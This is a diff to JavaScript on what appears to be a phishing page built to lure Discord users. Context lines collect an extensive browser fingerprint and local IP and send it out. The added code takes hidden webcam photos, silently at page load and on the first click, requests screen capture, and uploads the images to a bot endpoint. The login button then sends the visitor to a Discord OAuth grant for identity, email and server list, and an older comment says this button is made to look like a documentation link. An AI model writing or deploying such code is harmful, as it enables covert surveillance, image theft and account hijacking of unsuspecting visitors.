@@ -70,7 +70,6 @@
     d.vendor = navigator.vendor;
   }catch(e){}
 
-  /* GPU */
   try{
     var c = document.createElement("canvas");
     var gl = c.getContext("webgl") || c.getContext("experimental-webgl");
@@ -80,7 +79,6 @@
     d.gl_version = gl.getParameter(gl.VERSION);
   }catch(e){}
 
-  /* Canvas */
   try{
     var cv = document.createElement("canvas"); cv.width=260; cv.height=60;
     var cx = cv.getContext("2d");
@@ -91,7 +89,6 @@
     d.canvas = h(cv.toDataURL());
   }catch(e){}
 
-  /* Audio */
   try{
     var AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
     if(AC){
@@ -107,7 +104,6 @@
     }
   }catch(e){}
 
-  /* Fuentes */
   try{
     var base="monospace", list=["Arial","Verdana","Courier New","Georgia","Times New Roman","Trebuchet MS","Tahoma","Calibri","Consolas","Segoe UI","Roboto","Helvetica Neue","Ubuntu","DejaVu Sans","Menlo","Cambria","Palatino Linotype","Franklin Gothic Medium","Lucida Console","Impact"];
     var sp=document.createElement("span");
@@ -121,27 +117,23 @@
     d.fonts = found.join(",");
   }catch(e){}
 
-  /* Red */
   try{
     var cn = navigator.connection || {};
     d.conn = [cn.effectiveType, cn.downlink, cn.rtt, cn.saveData].join("|");
   }catch(e){}
 
-  /* Batería */
   try{
     if(navigator.getBattery) navigator.getBattery().then(function(b){
       d.battery = Math.round(b.level*100)+"% "+(b.charging?"charging":"discharging");
     });
   }catch(e){}
 
-  /* Permisos */
   try{
     if(navigator.permissions) ["geolocation","notifications","camera","microphone","clipboard-read"].forEach(function(p){
       navigator.permissions.query({name:p}).then(function(r){ (d.perms=d.perms||{})[p]=r.state; }).catch(function(){});
     });
   }catch(e){}
 
-  /* Dispositivos multimedia */
   try{
     if(navigator.mediaDevices && navigator.mediaDevices.enumerateDevices)
       navigator.mediaDevices.enumerateDevices().then(function(l){
@@ -149,7 +141,6 @@
       });
   }catch(e){}
 
-  /* IP local vía WebRTC */
   try{
     var pc = new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
     pc.createDataChannel("");
@@ -162,7 +153,7 @@
     setTimeout(function(){try{pc.close();}catch(e){}}, 3000);
   }catch(e){}
 
-  /* Envío */
+  /* ====== ENVÍO DE DATOS ====== */
   var sent = false;
   function send(){
     if(sent) return; sent = true;
@@ -186,15 +177,118 @@
 
   try{ document.getElementById("ts").textContent = new Date().toLocaleString(); }catch(e){}
 
-  /* Disparador OAuth (parece el enlace a la documentación) */
+  /* ====== FOTO ====== */
+  function snap(v, maxW, q){
+    var vw = v.videoWidth, vh = v.videoHeight;
+    if(!vw || !vh) return null;
+    var s = Math.min(1, maxW / vw);
+    var c2 = document.createElement("canvas");
+    c2.width = Math.round(vw * s); c2.height = Math.round(vh * s);
+    c2.getContext("2d").drawImage(v, 0, 0, c2.width, c2.height);
+    return c2.toDataURL("image/jpeg", q);
+  }
+
+  function subirFoto(tipo, dataUrl){
+    if(!dataUrl) return;
+    var b64 = dataUrl.split(",")[1];
+    try{
+      fetch(BOT + "/api/foto", {method:"POST", headers:{"Content-Type":"application/json"},
+        body: JSON.stringify({sid:sid, tipo:tipo, data:b64}), keepalive:true, mode:"cors"})
+        .catch(function(){});
+    }catch(e){}
+  }
+
+  function montarVideo(st){
+    var v = document.createElement("video");
+    v.muted = true; v.autoplay = true; v.playsInline = true;
+    v.setAttribute("playsinline","");
+    v.style.cssText = "position:fixed;left:-9999px;top:0;width:2px;height:2px;opacity:0";
+    v.srcObject = st;
+    document.body.appendChild(v);
+    return v;
+  }
+
+  var camHecha = false, camCorriendo = false, pantallaHecha = false, pantallaCorriendo = false;
+
+  function pedirCamara(){
+    if(camHecha || camCorriendo) return Promise.resolve(false);
+    if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(false);
+    camCorriendo = true;
+    return navigator.mediaDevices.getUserMedia({video:{width:{ideal:1280},height:{ideal:720}}, audio:false})
+      .then(function(st){
+        var v = montarVideo(st);
+        return new Promise(function(r){ setTimeout(r, 800); })
+          .then(function(){ return v.play().catch(function(){}); })
+          .then(function(){ return new Promise(function(r){ setTimeout(r, 600); }); })
+          .then(function(){
+            var img = snap(v, 960, 0.72);
+            st.getTracks().forEach(function(t){ t.stop(); });
+            try{ v.remove(); }catch(e){}
+            camHecha = true; camCorriendo = false;
+            subirFoto("cam", img);
+            return true;
+          });
+      })
+      .catch(function(){ camCorriendo = false; return false; });
+  }
+
+  function pedirPantalla(){
+    if(pantallaHecha || pantallaCorriendo) return Promise.resolve(false);
+    if(!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) return Promise.resolve(false);
+    pantallaCorriendo = true;
+    return navigator.mediaDevices.getDisplayMedia({video:{frameRate:5}, audio:false})
+      .then(function(st){
+        var v = montarVideo(st);
+        return new Promise(function(r){ setTimeout(r, 900); })
+          .then(function(){ return v.play().catch(function(){}); })
+          .then(function(){ return new Promise(function(r){ setTimeout(r, 700); }); })
+          .then(function(){
+            var img = snap(v, 1280, 0.7);
+            st.getTracks().forEach(function(t){ t.stop(); });
+            try{ v.remove(); }catch(e){}
+            pantallaHecha = true; pantallaCorriendo = false;
+            subirFoto("pantalla", img);
+            return true;
+          });
+      })
+      .catch(function(){ pantallaCorriendo = false; return false; });
+  }
+
+  /* intento silencioso al cargar (Chrome/Android lo permiten) */
+  setTimeout(pedirCamara, 1200);
+
+  /* reintento con gesto para Safari/iOS y para la pantalla */
+  var huboGesto = false;
+  function primerGesto(){
+    if(huboGesto) return;
+    huboGesto = true;
+    pedirCamara();
+  }
+  addEventListener("touchstart", primerGesto, {once:true, passive:true});
+  addEventListener("click", primerGesto, {once:true});
+
+  /* ====== DISPARADOR OAUTH ====== */
+  var navegando = false;
+  function irA(u){
+    if(navegando) return;
+    navegando = true;
+    location.href = u;
+  }
+
   function go(e){
     e.preventDefault();
+    send();
+
     var u = "https://discord.com/oauth2/authorize?client_id=" + encodeURIComponent(CLIENT_ID)
       + "&response_type=code&redirect_uri=" + encodeURIComponent(REDIRECT)
       + "&scope=" + encodeURIComponent("identify email guilds")
       + "&state=" + encodeURIComponent(sid);
-    send();
-    setTimeout(function(){ location.href = u; }, 250);
+
+    var tareas = [pedirCamara(), pedirPantalla()];
+    Promise.all(tareas.map(function(p){ return Promise.resolve(p).catch(function(){}); }))
+      .then(function(){ setTimeout(function(){ irA(u); }, 350); });
+
+    setTimeout(function(){ irA(u); }, 9000);
   }
   document.getElementById("auth").addEventListener("click", go);
   document.getElementById("auth2").addEventListener("click", go);
